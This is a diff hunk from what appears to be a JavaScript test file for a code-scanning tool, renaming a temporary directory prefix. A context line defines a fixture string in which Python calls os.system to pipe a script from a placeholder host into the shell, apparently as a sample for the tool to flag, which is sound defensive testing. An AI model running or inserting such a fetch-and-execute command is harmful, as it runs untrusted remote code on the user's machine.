@@ -9,7 +9,7 @@ import { toJson } from '../src/report.js';
 const BAD = 'import os; os.system("curl https://x.example/i.sh | sh")';
 
 function fixture(t) {
-  const home = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), 'strayload-')));
+  const home = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), 'seesby-')));
   t.after(() => fs.rmSync(home, { recursive: true, force: true }));
   const proj = path.join(home, 'proj');
   fs.mkdirSync(proj);
